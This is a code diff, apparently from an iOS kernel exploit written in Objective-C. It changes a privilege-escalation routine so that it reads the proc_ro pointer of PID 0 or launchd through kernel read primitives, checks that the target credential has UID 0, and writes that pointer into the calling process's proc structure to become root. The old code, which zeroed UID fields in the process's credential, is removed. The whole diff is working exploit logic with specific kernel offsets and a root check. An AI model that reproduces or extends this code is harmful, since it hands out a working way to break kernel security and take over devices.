@@ -1300,87 +1300,102 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     }
 
     uint32_t currentUID = (uint32_t)getuid();
+
+    // --- Resolve OUR process ---
     uint64_t c = 0, t = 0, p = 0, thread = 0, tro = 0, credential = 0;
     BOOL resolved = [self chainResolveFull:getpid() c:&c t:&t p:&p
                                     thread:&thread tro:&tro
                                credential:&credential];
     [self append:[NSString stringWithFormat:
-        @"ZERO chain ok=%d P=%#llx credential=%#llx uid=%u",
-        resolved, p, credential, currentUID]];
+        @"ZERO chain ok=%d P=%#llx uid=%u", resolved, p, currentUID]];
 
-    uint64_t procRo = 0, procCredential = 0;
+    uint64_t myProcRo = 0;
     if (p) {
-        krw_kreadbuf(p + 0x18, &procRo, sizeof(procRo));
-        if ([self chainLooksLikeKernelPointer:procRo]) {
-            krw_kreadbuf(procRo + 0x30, &procCredential,
-                         sizeof(procCredential));
+        krw_kreadbuf(p + 0x18, &myProcRo, sizeof(myProcRo));
+    }
+    [self append:[NSString stringWithFormat:
+        @"ZERO my_proc=%#llx my_proc_ro=%#llx", p, myProcRo]];
+    if (!p || ![self chainLooksLikeKernelPointer:myProcRo]) {
+        [self append:@"ZERO aborted: cannot resolve own proc/proc_ro"];
+        krw_kread_bulk_session_end();
+        return KRWStatusVerificationFailed;
+    }
+
+    // --- Resolve PID 0 (kernel_task) for its proc_ro ---
+    uint64_t kc = 0, kt = 0, kp = 0, kthread = 0, ktro = 0, kcred = 0;
+    BOOL kResolved = [self chainResolveFull:0 c:&kc t:&kt p:&kp
+                                     thread:&kthread tro:&ktro
+                                credential:&kcred];
+    uint64_t kernelProcRo = 0;
+    if (kp) {
+        krw_kreadbuf(kp + 0x18, &kernelProcRo, sizeof(kernelProcRo));
+    }
+    [self append:[NSString stringWithFormat:
+        @"ZERO kernel chain ok=%d kP=%#llx kProcRo=%#llx",
+        kResolved || kp != 0, kp, kernelProcRo]];
+
+    // If PID 0 didn't work, try PID 1 (launchd, also UID 0)
+    if (![self chainLooksLikeKernelPointer:kernelProcRo]) {
+        kc = kt = kp = kthread = ktro = kcred = 0;
+        kResolved = [self chainResolveFull:1 c:&kc t:&kt p:&kp
+                                     thread:&kthread tro:&ktro
+                                 credential:&kcred];
+        if (kp) {
+            krw_kreadbuf(kp + 0x18, &kernelProcRo, sizeof(kernelProcRo));
         }
-    }
-    [self append:[NSString stringWithFormat:
-        @"ZERO proc_ro=%#llx proc_cred=%#llx", procRo, procCredential]];
-
-    uint64_t targetCredential =
-        [self chainLooksLikeKernelPointer:credential] ?
-            credential : procCredential;
-    if (![self chainLooksLikeKernelPointer:targetCredential]) {
-        [self append:@"ZERO aborted: credential introuvable"];
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
-    }
-
-    uint8_t window[0x60];
-    memset(window, 0, sizeof(window));
-    int windowStatus = krw_kreadbuf(targetCredential, window, sizeof(window));
-    [self append:[NSString stringWithFormat:
-        @"ZERO ucred base=%#llx status=%d", targetCredential, windowStatus]];
-    if (windowStatus != KRWStatusOK) {
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
-    }
-    for (unsigned off = 0; off + 8 <= sizeof(window); off += 8) {
-        uint64_t word = 0;
-        memcpy(&word, window + off, 8);
         [self append:[NSString stringWithFormat:
-            @"ZERO ucred+%#x = %#llx", off, word]];
+            @"ZERO launchd chain ok=%d kP=%#llx kProcRo=%#llx",
+            kResolved || kp != 0, kp, kernelProcRo]];
     }
 
-    // End the KBULK session before writing: the non-composed exact write
-    // path uses its own ANE model loads and scratch setup.
+    if (![self chainLooksLikeKernelPointer:kernelProcRo]) {
+        [self append:@"ZERO aborted: cannot find root proc_ro"];
+        krw_kread_bulk_session_end();
+        return KRWStatusVerificationFailed;
+    }
+
+    // Verify the target proc_ro has UID 0
+    uint64_t kernelCredPtr = 0;
+    krw_kreadbuf(kernelProcRo + 0x30, &kernelCredPtr, sizeof(kernelCredPtr));
+    uint32_t kernelUID = UINT32_MAX;
+    if ([self chainLooksLikeKernelPointer:kernelCredPtr]) {
+        krw_kreadbuf(kernelCredPtr + 0x18, &kernelUID, sizeof(kernelUID));
+    }
+    [self append:[NSString stringWithFormat:
+        @"ZERO target_proc_ro=%#llx target_cred=%#llx target_uid=%u",
+        kernelProcRo, kernelCredPtr, kernelUID]];
+    if (kernelUID != 0) {
+        [self append:@"ZERO aborted: target proc_ro does not have UID 0"];
+        krw_kread_bulk_session_end();
+        return KRWStatusVerificationFailed;
+    }
+
     krw_kread_bulk_session_end();
 
-    uint32_t newUID = currentUID;
-    unsigned attempts = 0;
-    for (unsigned off = 0; off + 8 <= sizeof(window) && attempts < 4;
-         off += 8) {
-        uint64_t word = 0;
-        memcpy(&word, window + off, 8);
-        uint32_t low = (uint32_t)(word & 0xffffffffULL);
-        if (low != currentUID) continue;
-        uint64_t address = targetCredential + (uint64_t)off;
+    // --- Write kernel's proc_ro to our proc+0x18 ---
+    // The proc is in GEN3 (writable zone), not in the RO zone.
+    // The type-9 exact write targets a writable page, so it should succeed.
+    [self append:[NSString stringWithFormat:
+        @"ZERO REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=exact-type9",
+        p, myProcRo, kernelProcRo]];
+    int writeStatus = krw_kwrite64_exact(p + 0x18, kernelProcRo);
+    [self append:[NSString stringWithFormat:
+        @"ZERO REDIRECT status=%d", writeStatus]];
+    if (writeStatus != KRWStatusOK) {
         [self append:[NSString stringWithFormat:
-            @"ZERO try=%u address=%#llx word=%#llx route=exact-noncomposed",
-            attempts, address, word]];
-        // Use exact write (non-composed path for heap targets) instead of
-        // krw_kzero64 which uses the ANE zero carrier OOB and panics for
-        // heap addresses on H18.
-        int zeroStatus = krw_kwrite64_exact(address, 0);
-        [self append:[NSString stringWithFormat:
-            @"ZERO exact status=%d", zeroStatus]];
-        if (zeroStatus != KRWStatusOK) {
-            [self append:[NSString stringWithFormat:
-                @"ZERO exact write failed: %@", krw_last_error()]];
-            break;
-        }
-        newUID = (uint32_t)getuid();
-        [self append:[NSString stringWithFormat:
-            @"ZERO uid=%u euid=%u gid=%u",
-            newUID, (uint32_t)geteuid(), (uint32_t)getgid()]];
-        ++attempts;
-        if (newUID == 0) break;
+            @"ZERO REDIRECT failed: %@", krw_last_error()]];
+        return KRWStatusVerificationFailed;
     }
 
+    uint32_t newUID = (uint32_t)getuid();
+    uint32_t newEUID = (uint32_t)geteuid();
+    uint32_t newGID = (uint32_t)getgid();
     [self append:[NSString stringWithFormat:
-        @"ZERO done attempts=%u root=%d", attempts, newUID == 0 ? 1 : 0]];
+        @"ZERO uid=%u euid=%u gid=%u", newUID, newEUID, newGID]];
+
+    [self append:[NSString stringWithFormat:
+        @"ZERO done root=%d (redirect %#llx -> %#llx)",
+        newUID == 0 ? 1 : 0, myProcRo, kernelProcRo]];
 
     if (newUID == 0) {
         int bulkStatus = krw_kread_bulk_session_begin();
